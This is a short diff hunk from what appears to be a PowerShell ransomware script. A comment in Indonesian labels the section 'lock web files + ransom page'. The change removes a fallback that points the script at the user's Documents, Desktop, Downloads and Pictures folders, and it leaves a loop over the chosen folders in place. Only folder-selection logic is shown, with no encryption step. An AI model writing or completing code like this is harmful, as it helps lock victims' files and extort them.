@@ -71,9 +71,6 @@ foreach ($r in $roots) {
 
 # ---- 2) lock file web + halaman ransom ----
 $count = 0
-if ($roots.Count -eq 0) {
-  $roots = @("$env:USERPROFILE\Documents", "$env:USERPROFILE\Desktop", "$env:USERPROFILE\Downloads", "$env:USERPROFILE\Pictures")
-}
 
 foreach ($r in $roots) {
   if (-not (Test-Path $r)) { continue }
